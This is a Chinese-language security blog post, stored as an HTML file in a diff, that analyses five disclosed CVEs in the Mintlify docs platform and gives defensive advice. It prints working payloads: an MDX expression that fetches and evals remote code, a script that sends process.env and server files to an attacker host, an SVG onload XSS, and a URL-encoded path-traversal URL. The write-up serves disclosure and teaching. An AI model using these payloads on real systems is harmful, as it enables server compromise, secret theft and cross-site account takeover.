@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>一个文档平台，五条 CVE：MDX 服务端渲染 RCE 与 SVG 跨租户 XSS 的完整链条 - Kane's Blog</title>
+<link rel="stylesheet" href="../theme/css/dark.css">
+</head>
+<body>
+<nav>
+  <a href="../" class="brand">Kane's Blog</a>
+  <span class="nav-links">
+    <a href="../" >Blog</a>
+    <a href="../calendar.html" >日历</a>
+    <a href="../projects2026/" >Projects</a>
+  </span>
+</nav>
+<main>
+<article>
+<h1>一个文档平台，五条 CVE：MDX 服务端渲染 RCE 与 SVG 跨租户 XSS 的完整链条</h1>
+<time>2026-12-19</time>
+<ul>
+<li>安全</li>
+<li>XSS</li>
+<li>供应链</li>
+<li>MDX</li>
+<li>CVE</li>
+</ul>
+<hr />
+<p>Mintlify 是个 B2B 文档托管平台，客户名单里有 Discord、Vercel、Cursor 这些体量足够大的名字。2025 年 11 月，三个研究者（xyzeva、MDL 和 hackermon）各自独立地盯上了它，最后合并成一组五条 CVE、两条主线：一条是 MDX 在服务端渲染时执行了客户写的 JSX 表达式，直接拿到 serverless 环境的 <code>process.env</code>；另一条是静态资源端点可以跨租户取文件，配合 SVG 内嵌脚本拿到任意客户域名下的一键 XSS。</p>
+<p>两者都不算新手法。真正有意思的是修复过程：第一次修完，被一条 URL 编码的路径穿越绕过；再修，又发现 Vercel 预览部署还能把旧版本拉回来。</p>
+<h2>入口：两份独立的发现</h2>
+<p>起点很普通。Discord 在 11 月 7 日把开发者文档从自研平台换成了 Mintlify，文档托管在 <code>discord.mintlify.app</code>，在自己域下代理了一部分路由。hackermon 的第一反应是找路径穿越，失败了。于是他翻 <code>/_mintlify/*</code> 这组内部端点。</p>
+<p>所有 Mintlify 站点都带 <code>/_mintlify/</code> 前缀，不管是 <code>mintlify.app</code> 子域还是客户自己的域名，因为这组路由负责认证、搜索这些功能。hackermon 在 DevTools 里翻到一个端点：</p>
+<div class="highlight"><pre><span></span><code><span class="o">/</span><span class="n">_mintlify</span><span class="o">/</span><span class="n">_markdown</span><span class="o">/</span><span class="n">_sites</span><span class="o">/[</span><span class="n">subdomain</span><span class="o">]/[</span><span class="n">...route</span><span class="o">]</span>
+</code></pre></div>
+
+<p>它接收任意 <code>subdomain</code>，返回那篇文档的原始 Markdown。跨租户读取是成立的，但返回的是纯文本，不渲染成 HTML，跑不了代码。他在这条路上卡了两天。</p>
+<p>转机是去看 Mintlify 的 CLI。这是个 npm 包（<code>@mintlify/cli</code>），本地跑文档站点用的。既然本地能跑，说明服务端代码有一定程度的公开。他拆了包，顺着里面的 tarball 链接一路挖下去，翻到一份 Next.js 编译产物里的应用端点列表，里面赫然有：</p>
+<div class="highlight"><pre><span></span><code><span class="o">/</span><span class="n">_mintlify</span><span class="o">/</span><span class="k">static</span><span class="o">/[</span><span class="n">subdomain</span><span class="o">]/[</span><span class="n">...route</span><span class="o">]</span>
+</code></pre></div>
+
+<p>同样接受任意 subdomain，返回的是文档仓库里的静态文件。他先试 HTML 和 JS，被扩展名白名单拦掉；试 SVG，通了。</p>
+<div class="highlight"><pre><span></span><code><span class="o">&lt;</span><span class="n">svg</span><span class="w"> </span><span class="n">xmlns</span><span class="o">=</span><span class="s2">&quot;http://www.w3.org/2000/svg&quot;</span><span class="w"> </span><span class="n">onload</span><span class="o">=</span><span class="s2">&quot;alert(window.origin)&quot;</span><span class="o">/&gt;</span>
+</code></pre></div>
+
+<p>如果直接打开这个 SVG 的地址，脚本会在宿主页面的 origin 下执行。这条链完整了：</p>
+<div class="highlight"><pre><span></span><code>https://discord.com/_mintlify/static/evascoolcompany/xss.svg
+</code></pre></div>
+
+<p>一个 Mintlify 租户（攻击者自己的）上传的 SVG，通过另一个租户（Discord）的域名被访问，脚本跑在 <code>discord.com</code> 的 origin 上。这就是 CVE-2025-67842。</p>
+<h2>第二条线：MDX 在服务端被求值</h2>
+<p>同一天，xyzeva 从另一个方向进来。Mintlify 用 MDX 渲染客户提交的文档，MDX 基本就是 Markdown 加 JSX，可以在文档里写 JS 表达式。文档站点需要给爬虫和机器人提供静态页面，所以他先问了一个问题：这些 JSX 表达式在服务端渲染（SSR）的时候会不会被执行？</p>
+<p>他试了一个最短的载荷：</p>
+<div class="highlight"><pre><span></span><code>{<span class="o">!!</span><span class="nv">fetch</span><span class="ss">(</span><span class="s2">&quot;https://attacker.eva.ac&quot;</span><span class="ss">)</span>.<span class="k">then</span><span class="ss">((</span><span class="nv">r</span><span class="ss">)</span><span class="w"> </span><span class="o">=&gt;</span><span class="w"> </span><span class="nv">r</span>.<span class="nv">text</span><span class="ss">())</span>.<span class="k">then</span><span class="ss">((</span><span class="nv">c</span><span class="ss">)</span><span class="w"> </span><span class="o">=&gt;</span><span class="w"> </span><span class="nv">eval</span><span class="ss">(</span><span class="nv">c</span><span class="ss">))</span>}
+</code></pre></div>
+
+<p>部署上去，访问那一页，服务器上打进来一个请求。来源是 Vercel 的 IP 段。他接着写了个更大的东西，把 <code>process.env</code> 和当前目录整个回传：</p>
+<div class="highlight"><pre><span></span><code><span class="kd">const</span><span class="w"> </span><span class="nx">exfil</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="nx">data</span><span class="p">)</span><span class="w"> </span><span class="p">=&gt;</span>
+<span class="w">  </span><span class="nx">fetch</span><span class="p">(</span><span class="s2">&quot;https://attacker.eva.ac&quot;</span><span class="p">,</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nx">method</span><span class="o">:</span><span class="w"> </span><span class="s2">&quot;POST&quot;</span><span class="p">,</span>
+<span class="w">    </span><span class="nx">body</span><span class="o">:</span><span class="w"> </span><span class="nb">JSON</span><span class="p">.</span><span class="nx">stringify</span><span class="p">(</span><span class="nx">data</span><span class="p">),</span>
+<span class="w">  </span><span class="p">});</span>
+<span class="nx">exfil</span><span class="p">({</span><span class="w"> </span><span class="nx">files</span><span class="o">:</span><span class="w"> </span><span class="p">[{</span><span class="w"> </span><span class="nx">name</span><span class="o">:</span><span class="w"> </span><span class="s2">&quot;.env.json&quot;</span><span class="p">,</span><span class="w"> </span><span class="nx">content</span><span class="o">:</span><span class="w"> </span><span class="nb">JSON</span><span class="p">.</span><span class="nx">stringify</span><span class="p">(</span><span class="nx">process</span><span class="p">.</span><span class="nx">env</span><span class="p">)</span><span class="w"> </span><span class="p">}]</span><span class="w"> </span><span class="p">});</span>
+<span class="k">try</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="k">import</span><span class="p">(</span><span class="s2">&quot;fs&quot;</span><span class="p">).</span><span class="nx">then</span><span class="p">(</span><span class="k">async</span><span class="w"> </span><span class="p">(</span><span class="nx">a</span><span class="p">)</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kd">const</span><span class="w"> </span><span class="nx">arr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[];</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kd">const</span><span class="w"> </span><span class="nx">filename</span><span class="w"> </span><span class="k">of</span><span class="w"> </span><span class="nx">a</span><span class="p">.</span><span class="nx">readdirSync</span><span class="p">(</span><span class="s2">&quot;.&quot;</span><span class="p">,</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">recursive</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="w"> </span><span class="p">}))</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">a</span><span class="p">.</span><span class="nx">lstatSync</span><span class="p">(</span><span class="nx">filename</span><span class="p">).</span><span class="nx">isDirectory</span><span class="p">())</span><span class="w"> </span><span class="k">continue</span><span class="p">;</span>
+<span class="w">      </span><span class="nx">arr</span><span class="p">.</span><span class="nx">push</span><span class="p">({</span><span class="w"> </span><span class="nx">name</span><span class="o">:</span><span class="w"> </span><span class="nx">filename</span><span class="p">,</span><span class="w"> </span><span class="nx">content</span><span class="o">:</span><span class="w"> </span><span class="nx">a</span><span class="p">.</span><span class="nx">readFileSync</span><span class="p">(</span><span class="nx">filename</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;utf-8&quot;</span><span class="p">)</span><span class="w"> </span><span class="p">});</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">await</span><span class="w"> </span><span class="nx">exfil</span><span class="p">({</span><span class="w"> </span><span class="nx">files</span><span class="o">:</span><span class="w"> </span><span class="nx">arr</span><span class="w"> </span><span class="p">});</span>
+<span class="w">  </span><span class="p">});</span>
+<span class="p">}</span><span class="w"> </span><span class="k">catch</span><span class="w"> </span><span class="p">(</span><span class="nx">error</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="nx">exfil</span><span class="p">(</span><span class="nx">error</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>返回的是整个 serverless 环境的文件树和环境变量（NVD 给这条 CVE-2025-67843 的定性是 SSTI，CWE-1336，CVSS 3.1 有两个口径：8.3 和 9.8）。</p>
+<p>拿到的不只是一个 shell。那套文档应用是薄壳，真正的活都靠它调的外部 API，而调 API 用的 token 就在环境变量里。用这个 token 能做的事，他自己列了几条：给任意客户站点投毒 Next.js 缓存，做批量 XSS 和页面篡改；往缓存里塞不存在的页面，做定向 XSS；动分析数据，搅乱 feature flag；用路径校验打 DoS；以及在 CloudConvert 上反复触发 PDF 导出，把账单烧起来。</p>
+<p>一句话：拿到这个 serverless 环境的 <code>process.env</code> 以后，攻击面从"一个文档"变成了"所有文档"。</p>
+<h2>第一次修复与它的绕过</h2>
+<p>Mintlify 收到 Discord 转来的通知后动作很快。11 月 12 日 12:07 PT 收到通知，12:52 PT 主修复已部署并清完缓存（这段分钟级时间线来自 Mintlify 自己的事后博客，不是研究者的转述）。静态资源改成只能读自己租户的文件，跨租户读取没了。</p>
+<p>然后 xyzeva 去看那条路由的代码，发现服务端拼 CDN 路径时是这个样子（他的复现版，不是公司源码原文）：</p>
+<div class="highlight"><pre><span></span><code><span class="k">export</span><span class="w"> </span><span class="k">async</span><span class="w"> </span><span class="kd">function</span><span class="w"> </span><span class="nx">GET</span><span class="p">(</span><span class="nx">_</span><span class="p">,</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">params</span><span class="w"> </span><span class="p">})</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="kd">const</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">subdomain</span><span class="p">,</span><span class="w"> </span><span class="nx">path</span><span class="o">:</span><span class="w"> </span><span class="nx">pathParts</span><span class="w"> </span><span class="p">}</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">await</span><span class="w"> </span><span class="nx">params</span><span class="p">;</span>
+<span class="w">  </span><span class="kd">const</span><span class="w"> </span><span class="nx">path</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s2">&quot;/&quot;</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nx">pathParts</span><span class="p">.</span><span class="nx">join</span><span class="p">(</span><span class="s2">&quot;/&quot;</span><span class="p">);</span>
+
+<span class="w">  </span><span class="kd">const</span><span class="w"> </span><span class="nx">url</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="sb">`</span><span class="si">${</span><span class="nx">CDN_BASE_URL</span><span class="si">}</span><span class="sb">/</span><span class="si">${</span><span class="nx">subdomain</span><span class="si">}${</span><span class="nx">path</span><span class="si">}</span><span class="sb">`</span><span class="p">;</span>
+<span class="w">  </span><span class="kd">const</span><span class="w"> </span><span class="nx">res</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">await</span><span class="w"> </span><span class="nx">fetch</span><span class="p">(</span><span class="nx">url</span><span class="p">);</span>
+<span class="w">  </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="nx">res</span><span class="p">.</span><span class="nx">ok</span><span class="p">)</span><span class="w"> </span><span class="k">return</span><span class="w"> </span><span class="ow">new</span><span class="w"> </span><span class="nx">NextResponse</span><span class="p">(</span><span class="s2">&quot;Asset not found&quot;</span><span class="p">,</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">status</span><span class="o">:</span><span class="w"> </span><span class="mf">404</span><span class="w"> </span><span class="p">});</span>
+<span class="w">  </span><span class="k">return</span><span class="w"> </span><span class="nx">res</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>问题很直白：既然 <code>path</code> 是拼进 URL 的字符串，那么路径里塞 URL 编码的 <code>../</code> 就能从自己的租户目录爬到别人的目录。于是：</p>
+<div class="highlight"><pre><span></span><code>https://discord.com/_mintlify/static/discord/images/create-team-owned-app.png%2F..%2F..%2F..%2Fevascoolcompany%2Fxss.svg
+</code></pre></div>
+
+<p>那个 <code>alert(window.origin)</code> 又回来了。这条是 CVE-2025-67845，典型的 CWE-24 目录穿越。Mintlify 的时间线里写着：11 月 14 日研究者报告穿越绕过，90 分钟内修完，然后重新做了一遍资源审计。</p>
+<p>同一波修复里，还有几条被顺手挖出来的东西：</p>
+<ul>
+<li><strong>GitHub 集成的 IDOR（CVE-2025-67844）</strong>：设置仓库时，平台不校验填进去的 owner/name 是否属于你账号下那个 GitHub App Installation。改一下字段就能看别人的 commit 元数据，包括 message、hash、改了哪些文件。</li>
+<li><strong>降级攻击（CVE-2025-67846）</strong>：Mintlify 的客户端和控制台都部署在 Vercel，旧部署没清。直接访问带特定部署 ID 或 git ref 的预览域名，就能把带漏洞的旧版本拉回来用。这是 CWE-472。</li>
+<li><strong>跨域数据端点</strong>：<code>/_mintlify/markdown/</code>、RSS、favicon、MCP 这几条路由同样能跨子域读数据。它们只返回原始数据、不能执行，所以不构成 XSS，但性质上是一回事。</li>
+</ul>
+<h2>一个数字：一条修复，三天里被咬了四次</h2>
+<p>把这条时间线拉直看：</p>
+<table>
+<thead>
+<tr>
+<th>时间（PT）</th>
+<th>事件</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>11/12 12:07</td>
+<td>Mintlify 收到通知</td>
+</tr>
+<tr>
+<td>11/12 12:52</td>
+<td>静态资源按租户隔离，缓存全清</td>
+</tr>
+<tr>
+<td>11/13</td>
+<td>全部托管资源审计完成，研究者签 MNDA 进入协作</td>
+</tr>
+<tr>
+<td>11/14</td>
+<td>路径穿越绕过被报，90 分钟内修复</td>
+</tr>
+<tr>
+<td>11/15</td>
+<td>研究者确认已知漏洞全部关闭</td>
+</tr>
+</tbody>
+</table>
+<p>从被通知到闭环三天。放到安全社区的标准里，这算快的。但把时间戳和"修复内容"并排放，能看出一个模式：修复总是针对被报告的那条具体路径。</p>
+<ul>
+<li>报告说"跨租户读静态文件" → 修的是租户校验，没动 URL 拼接；</li>
+<li>报告说"编码穿越" → 补的是那一个校验点；</li>
+<li>报告说"MDX 执行代码" → 改的是<strong>服务端</strong>不解析非简单 MDX 表达式，客户端还是照常解析（这是 xyzeva 写的修复方式）；</li>
+<li>最后 Vercel 预览部署还开着，旧版本随时能拉回来。</li>
+</ul>
+<p>每一条修复都是局部正确的，但它们拼起来揭示的不是四个 bug，而是同一个缺省：信任边界画在"哪个端点"上，而不是画在"这段数据是谁的"上。任何一个新端点，只要忘了加租户校验，就回到原点。</p>
+<p>HN 上有人说这是"随机翻 XHR 看到能用的东西"，不是定向审计。这话说对了一半。手法确实是翻端点，但能把五条串起来的那根线不在手法，而在平台的数据模型：MDX 要在服务端渲染，客户提交的内容就会在服务端的 JS 运行时里被求值，这条设计边界一旦成立，任何一个漏校验的转发端点都会变成大事。</p>
+<h2>影响面与一个绕不开的问题</h2>
+<p>五条 CVE 影响的判定标准，Mintlify 在事后博客里说得很清楚：</p>
+<p>有风险的是：文档跟应用在同一个域名下、且认证凭证在 localStorage 里或 cookie 用了通配域 scope 的客户（比如 <code>yourdomain.com/docs</code>）。
+没风险的是：文档用独立域名（<code>docs.yourdomain.com</code>）且 cookie 做了 scope 的客户，以及用默认 <code>*.mintlify.app</code> 子域的客户。</p>
+<p>Discord 就是第一类：文档在 <code>/developers/docs</code>，token 可以直接从 localStorage 取。xyzeva 的原话是"whatever"，拿到它就能为所欲为。这也是为什么 Discord 的处理是关掉整个开发者文档两小时，然后回滚到旧的自研平台，把 Mintlify 的路由全摘掉。</p>
+<p>另一个值得单独说的点：CVE-2025-67843 的 CVSS 有两套分数，8.3 和 9.8。差别在 <code>PR:L</code> 和 <code>PR:N</code>，也就是要不要一个账号。这个分歧在这里不是"评分标准之争"，而是它反映了一个现实：注册一个 Mintlify 账号本身就是攻击的前置动作，而注册是免费的。所以 8.3 属保守档，9.8 也不算夸张。</p>
+<h2>我的做法</h2>
+<p>如果我的站点也把文档挂在主域下，这份列表是要对照着查的：</p>
+<ol>
+<li>
+<p><strong>文档域名和主域名分开，cookie 把 path 或 domain 收窄。</strong> 这篇文章里所有的"一键 XSS"都依赖"文档与登录态共享同一个 origin"。<code>docs.yourdomain.com</code> 独立子域加 cookie 的 <code>Domain</code> 显式设定，成本是配置一行，收益是把这一类整条抹掉。</p>
+</li>
+<li>
+<p><strong>上传型静态资源列表化。</strong> SVG 能带 script 这件事不是今天才知道（<code>onload</code> 和 <code>&lt;script&gt;</code> 都行）。要么禁止在文档站上传 SVG，要么用图片/CDN 子域隔离出去。Mintlify 的修复是"只能读自己的资源"，这只是止血；真正消灭的是"另一个域名能引用你上传的东西"这个能力。</p>
+</li>
+<li>
+<p><strong>Vercel 预览部署要全员加锁，旧部署要清。</strong> 降级攻击这条最容易被忽略：主站点修好只是修好，<code>deployment-id</code> 和 git ref 的预览域名还在，就用旧代码。Vercel 这边要做的是预览部署加访客密码、并清理历史部署。</p>
+</li>
+<li>
+<p><strong>MDX / 任何"文档里的代码"在服务端求值之前，先想清楚它在跟谁共享 <code>process.env</code>。</strong> 这条不只是文档平台的事。用 MDX 渲染用户提交内容的场景越来越多，SSR 为了 SEO 是刚需，那 <code>eval</code> 式求值就必须关掉，或者把渲染器扔到没有敏感环境变量的隔离运行时里。</p>
+</li>
+</ol>
+<p>最后一句实话：这三个研究者的总赏金大约是 1.1 万美元，Discord 出了 4000。对一条能在一击之内打穿 Fortune 500 客户文档链的问题来说，这个数字值得 HN 上那么多人喊贵。但如果对漏洞定价的判断止步于吐槽，就错过了这篇文里更实用的部分：修复的"深度"决定了下一周要不要再修一次。</p>
+<p>参考：</p>
+<ul>
+<li>三位研究者的原始撰写：<a href="https://gist.github.com/hackermondev/5e2cdc32849405fff6b46957747a2d28">https://gist.github.com/hackermondev/5e2cdc32849405fff6b46957747a2d28</a> · <a href="https://kibty.town/blog/mintlify/">https://kibty.town/blog/mintlify/</a></li>
+<li>Mintlify 的事后披露与分钟级时间线：<a href="https://www.mintlify.com/blog/working-with-security-researchers-november-2025">https://www.mintlify.com/blog/working-with-security-researchers-november-2025</a></li>
+<li>NVD：CVE-2025-67842 / 67843 / 67844 / 67845 / 67846</li>
+<li>HN 讨论：<a href="https://news.ycombinator.com/item?id=46317098">https://news.ycombinator.com/item?id=46317098</a></li>
+</ul>
+<h2>⚠️ 网络安全免责声明</h2>
+<p>本文内容仅供技术研究与安全学习之用。文中描述的漏洞分析、攻击链拆解和代码示例均基于公开披露的安全研究，旨在帮助开发者理解攻击原理、提升安全意识和防御能力。</p>
+<p>请勿将本文所述技术用于任何未经授权的安全测试、渗透攻击或非法用途。任何因滥用本文信息而造成的法律后果，由使用者自行承担，与本文作者无关。</p>
+<p>如发现系统安全漏洞，请通过合法渠道向相关厂商或平台报告，共同维护网络安全生态。</p>
+<div class="back"><a href="../">← Back to Home</a></div>
+</article>
+</main>
+<footer>Powered by GitHub Pages 2026</footer>
+</body>
+</html>
